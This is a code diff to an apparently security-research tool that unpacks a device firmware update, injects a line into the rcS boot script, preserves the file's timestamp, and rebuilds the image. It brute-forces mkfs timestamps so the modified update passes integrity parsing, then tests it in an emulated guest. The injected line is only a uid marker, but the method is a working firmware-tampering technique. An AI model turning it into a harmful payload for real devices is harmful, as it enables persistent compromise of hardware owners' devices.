@@ -47,6 +47,12 @@ PROFILES = {
         "bin_sha256": "44b00b9e59ce6c61f398dc05b3c02d2a0bb8423b86752dae28cd42c8b3a9def1",
         "marker_label": "PF97_UPDATE_GUEST_UID",
     },
+    "da77-ws02-1.1.08": {
+        "model": "SPH-DA77DAB", "soc_version": "PIO_WS02_1.1.08",
+        "zip_sha256": "ee9be5e5a893dd176f0dfed58cc8376f0062ba5b19542e998e47e20131007d6d",
+        "bin_sha256": "3a44761785bb3638480e8f47a0726d844968298c252988b1c080c2f3f86cc202",
+        "marker_label": "DA77_UPDATE_GUEST_UID",
+    },
 }
 GUEST_INIT = """#!/bin/sh
 /bin/busybox mount -t devtmpfs devtmpfs /dev
@@ -75,25 +81,30 @@ def squashfs_from_image(image: bytes, root: Path) -> tuple[int, int, Path]:
     return offset, size, output
 
 
-def patch_rootfs(stock: Path, output: Path, work: Path, marker_label: str) -> None:
+def patch_rootfs(stock: Path, output: Path, work: Path,
+                 marker_label: str, mkfs_time: int) -> None:
     work.mkdir(parents=True, exist_ok=True)
     tree = work / "tree"
-    subprocess.run(["unsquashfs", "-d", str(tree), str(stock)],
-                   check=True, capture_output=True)
+    if not tree.exists():
+        subprocess.run(["unsquashfs", "-d", str(tree), str(stock)],
+                       check=True, capture_output=True)
     boot = tree / "etc/init.d/rcS"
     source = boot.read_text()
     anchor = "mdev -s\n"
-    if source.count(anchor) != 1 or marker_label in source:
+    if source.count(anchor) != 1:
         raise ValueError("stock rcS marker location changed")
-    original_time = boot.stat().st_mtime_ns
-    patch = (f'printf "{marker_label}=%s\\n" "$(id -u)" > '
-             '/tmp/pwnoneer_update_boot_marker\n'
-             'cat /tmp/pwnoneer_update_boot_marker > /dev/console\n')
-    boot.write_text(source.replace(anchor, anchor + patch))
-    os.utime(boot, ns=(original_time, original_time))
+    if marker_label not in source:
+        original_time = boot.stat().st_mtime_ns
+        patch = (f'printf "{marker_label}=%s\\n" "$(id -u)" > '
+                 '/tmp/pwnoneer_update_boot_marker\n'
+                 'cat /tmp/pwnoneer_update_boot_marker > /dev/console\n')
+        boot.write_text(source.replace(anchor, anchor + patch))
+        os.utime(boot, ns=(original_time, original_time))
+    if output.exists():
+        output.unlink()
     subprocess.run(["mksquashfs", str(tree), str(output), "-comp", "lzo",
                     "-Xcompression-level", "9", "-b", "32768", "-noappend",
-                    "-no-exports", "-no-tailends", "-all-root", "-mkfs-time", "0",
+                    "-no-exports", "-no-tailends", "-all-root", "-mkfs-time", str(mkfs_time),
                     "-processors", "2"], check=True, capture_output=True)
 
 
@@ -205,13 +216,24 @@ def probe(profile_name: str, source_zip: Path, kernel: Path, stock_log: Path,
     with tempfile.TemporaryDirectory(prefix="gemini-update-probe-") as directory:
         work = Path(directory)
         with zipfile.ZipFile(source_zip) as archive:
-            stock_image = archive.read("update/CUST_PIO.BIN")
+            members = [name for name in archive.namelist() if name.endswith("CUST_PIO.BIN")]
+            if len(members) != 1:
+                raise ValueError("expected exactly one CUST_PIO.BIN")
+            stock_image = archive.read(members[0])
         _, size, stock_rootfs = squashfs_from_image(stock_image, work)
         rebuilt_rootfs = work / "rebuilt-rootfs.sqfs"
-        patch_rootfs(stock_rootfs, rebuilt_rootfs, work / "patch",
-                     profile["marker_label"])
-        modified_image, companion, changed_chunks = rebuild_update(
-            stock_image, rebuilt_rootfs.read_bytes())
+        for mkfs_time in range(32):
+            patch_rootfs(stock_rootfs, rebuilt_rootfs, work / "patch",
+                         profile["marker_label"], mkfs_time)
+            try:
+                modified_image, companion, changed_chunks = rebuild_update(
+                    stock_image, rebuilt_rootfs.read_bytes())
+                break
+            except ValueError as error:
+                if "MD5 contains NUL" not in str(error):
+                    raise
+        else:
+            raise ValueError("could not build a NUL-free private update in 32 timestamp trials")
         modified_zip = work / "OFFLINE_ONLY_DO_NOT_FLASH.zip"
         private_zip(modified_zip, modified_image, companion)
         checks = inspect(modified_zip)
@@ -247,6 +269,7 @@ def probe(profile_name: str, source_zip: Path, kernel: Path, stock_log: Path,
             "chunk_literals_matched": checks["chunk_literals_matched"],
             "chunk_count": checks["chunk_count"],
             "rootfs_changed_chunks": changed_chunks,
+            "rootfs_mkfs_time": mkfs_time,
             "stock_guest_initrd_sha256": stock_initrd_sha,
             "modified_guest_initrd_sha256": modified_initrd_sha,
             "stock_guest_marker": stock_marker,
